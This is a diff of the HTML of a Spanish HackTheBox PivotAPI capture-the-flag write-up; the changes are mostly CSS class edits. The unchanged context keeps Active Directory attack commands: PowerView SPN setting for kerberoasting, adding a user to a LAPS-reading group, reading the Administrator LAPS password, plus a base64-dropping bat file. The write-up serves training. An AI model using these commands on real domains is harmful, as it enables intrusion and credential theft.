@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -374,7 +373,7 @@ drw-rw-rw-          0  Sun Aug  9 11:40:36 2020 ..
 <a href="/hackthebox/pivotapi/4.png" target="_blank"><div><p><img src="/hackthebox/pivotapi/4.png"></p></div></a>
 
 <p class="plain-text">El archivo <code class="language-plaintext highlighter-rouge">bat</code> inicia haciendo un par de comprobaciones de usuario, despues guarda una data en <code class="language-plaintext highlighter-rouge">base64</code> en un archivo <code class="language-plaintext highlighter-rouge">oracle.txt</code>, despues crea un archivo de <code class="language-plaintext highlighter-rouge">powershell</code> que lo convierte en un <code class="language-plaintext highlighter-rouge">exe</code> y lo ejecuta, finalmente borra los archivos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="bat"><div class="highlight"><pre class="highlight">
 <code><span class="o">@shift</span><span class="p"> /</span><span class="mi">0
 </span><span class="o">@echo </span><span class="p">off
 
@@ -403,7 +402,7 @@ c:\programdata\restart-service.exe
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos modificar el <code class="language-plaintext highlighter-rouge">bat</code> para quitar las lineas donde hace <code class="language-plaintext highlighter-rouge">comprobaciones</code> y borra archivos, para asi poder ver en que consisten los <code class="language-plaintext highlighter-rouge">archivos</code> que este crea</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="bat"><div class="highlight"><pre class="highlight">
 <code><span class="o">@echo </span><span class="p">off
 
 </span><span class="o">echo </span><span class="p">TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA </span><span class="o">></span><span class="p"> c:\programdata\oracle.txt
@@ -662,7 +661,7 @@ PS C:\Users\svc_mssql\Documents></span>
 <br><h3 class="post-title">Shell - 3v4s10n</h3><br>
 
 <p class="plain-text">En el escritorio del usuario <code class="language-plaintext highlighter-rouge">svc_mssql</code> nos encontramos 2 archivos, el primero es una <code class="language-plaintext highlighter-rouge">nota</code> que nos dice que usemos las credenciales para conectarnos a <code class="language-plaintext highlighter-rouge">ssh</code>, ya que el proxy en <code class="language-plaintext highlighter-rouge">mssql</code> nos puede dar varios problemas al usarlo por un largo tiempo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_mssql\Desktop> </span><span class="am">dir</span><span class="p">
 
     Directorio: C:\Users\svc_mssql\Desktop
@@ -678,7 +677,7 @@ PS C:\Users\svc_mssql\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Tambien hay un archivo <code class="language-plaintext highlighter-rouge">kdbx</code> el cual es un archivo para <code class="language-plaintext highlighter-rouge">keepass</code>, lo descargamos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\svc_mssql\Desktop> </span><span class="am">download </span><span class="p">credentials.kdbx credentials.kdbx
 </span><span class="az">
 Info: Downloading C:\Users\svc_mssql\Desktop\credentials.kdbx to credentials.kdbx  
@@ -751,7 +750,7 @@ PS C:\Users\3v4Si0N></span>
 <a href="/hackthebox/pivotapi/12.png" target="_blank"><div><p><img src="/hackthebox/pivotapi/12.png"></p></div></a>
 
 <p class="plain-text">Usando el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView.ps1</a> como el usuario 3v4Si0N podemos setearle un <code class="language-plaintext highlighter-rouge">SPN</code> al usuario Dr.Zaiuss y asi hacer a este usuario vulnerable a un <code class="language-plaintext highlighter-rouge">kerberoasting</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\3v4Si0N> </span><span class="am">Import-Module</span><span class="p"> .\PowerView.ps1
 PS C:\Users\3v4Si0N> </span><span class="am">Set-DomainObject </span><span class="c1">-Identity </span><span class="p">Dr.Zaiuss </span><span class="c1">-Set </span><span class="p">@{serviceprincipalname=</span><span class="az">'not/exist'</span><span class="p">}  
 PS C:\Users\3v4Si0N></span>
@@ -802,7 +801,7 @@ PS C:\Users\Dr.Zaiuss\Documents></span>
 <br><h3 class="post-title">Shell - superfume</h3><br>
 
 <p class="plain-text">En <code class="language-plaintext highlighter-rouge">bloodhound</code> veiamos que Dr.Zaiuss tiene privilegios <code class="language-plaintext highlighter-rouge">GenericAll</code> sobre el usuario Superfume asi que repetimos el proceso de antes para setearle el <code class="language-plaintext highlighter-rouge">SPN</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Dr.Zaiuss\Documents> </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1
 PS C:\Users\Dr.Zaiuss\Documents> </span><span class="am">Set-DomainObject </span><span class="c1">-Identity </span><span class="p">superfume </span><span class="c1">-Set</span><span class="p"> @{serviceprincipalname=</span><span class="az">'not/existing'</span><span class="p">}  
 PS C:\Users\Dr.Zaiuss\Documents></span>
@@ -853,7 +852,7 @@ PS C:\Users\superfume\Documents></span>
 <br><h3 class="post-title">Shell - jari</h3><br>
 
 <p class="plain-text">En el directorio <code class="language-plaintext highlighter-rouge">C:\</code> nos encontramos con un directorio <code class="language-plaintext highlighter-rouge">Developers</code> donde dentro hay otros directorios con los nombres de los usuarios <code class="language-plaintext highlighter-rouge">Jari</code> y <code class="language-plaintext highlighter-rouge">Superfume</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">dir</span><span class="p">
 
     Directorio: C:\
@@ -882,7 +881,7 @@ PS C:\Developers></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Dentro de <code class="language-plaintext highlighter-rouge">Superfume</code> no encontramos nada interesante pero en <code class="language-plaintext highlighter-rouge">Jari</code> existen 2 archivos, el primero es un programa en <code class="language-plaintext highlighter-rouge">C#</code> y un compilado con extension <code class="language-plaintext highlighter-rouge">exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Developers> </span><span class="am">cd </span><span class="p">Jari
 PS C:\Developers\Jari> </span><span class="am">dir</span><span class="p">
 
@@ -909,7 +908,7 @@ PS C:\Developers\Jari></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el <code class="language-plaintext highlighter-rouge">program.cs</code> la parte que nos podria interesar que es password es igual a nada</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="cs"><div class="highlight"><pre class="highlight">
 <code><span class="no">string </span><span class="p">password </span><span class="o">= </span><span class="s">""</span><span class="p">;
 </span><span class="o">for</span><span class="p"> (</span><span class="no">int </span><span class="p">x </span><span class="o">= </span><span class="mi">0</span><span class="p">; x </span><span class="o">< </span><span class="p">password.Length; x</span><span class="o">++</span><span class="p">)  
 {
@@ -967,7 +966,7 @@ PS C:\Users\jari\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora que tenemos privilegio <code class="language-plaintext highlighter-rouge">GenericAll</code> sobre el grupo <code class="language-plaintext highlighter-rouge">Laps Read</code> definimos las credenciales del usuario <code class="language-plaintext highlighter-rouge">Gibdeon</code> y agregamos al usuario <code class="language-plaintext highlighter-rouge">Jari</code> al grupo <code class="language-plaintext highlighter-rouge">Laps Read</code></a>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\jari\Documents> </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1
 PS C:\Users\jari\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'password123#' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\jari\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'licordebellota.htb\gibdeon'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
@@ -976,7 +975,7 @@ PS C:\Users\jari\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Si ahora revisamos los <code class="language-plaintext highlighter-rouge">grupos</code> a los que pertenece <code class="language-plaintext highlighter-rouge">Jari</code> podemos ver Laps Read</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\jari\Documents> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">Jari | </span><span class="am">Select </span><span class="p">Name  
 
 Name
@@ -991,7 +990,7 @@ PS C:\Users\jari\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente podemos leer la propiedad <code class="language-plaintext highlighter-rouge">ms-mcs-AdmPwd</code> del dominio y el output que esto nos muestra la contraseña del usuario <code class="language-plaintext highlighter-rouge">Administrador</code> en texto plano</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\jari\Documents> </span><span class="am">Get-DomainObject </span><span class="p">PIVOTAPI </span><span class="c1">-Properties </span><span class="az">'ms-mcs-AdmPwd'</span><span class="p">  
 
 ms-mcs-admpwd
@@ -1188,7 +1187,7 @@ SQL></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Como no tenemos conexion crearemos un archivo <code class="language-plaintext highlighter-rouge">shell.bat</code> que ejecutara el comando <code class="language-plaintext highlighter-rouge">whoami</code> y leera la flag, depositaremos el <code class="language-plaintext highlighter-rouge">output</code> en un archivo txt</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="bat"><div class="highlight"><pre class="highlight">
 <code><span class="p">whoami </span><span class="o">> </span><span class="p">C:\ProgramData\output.txt
 type C:\Users\cybervaca\Desktop\root.txt </span><span class="o">>></span><span class="p"> C:\ProgramData\output.txt  </span>
 </code></pre></div></div><br>
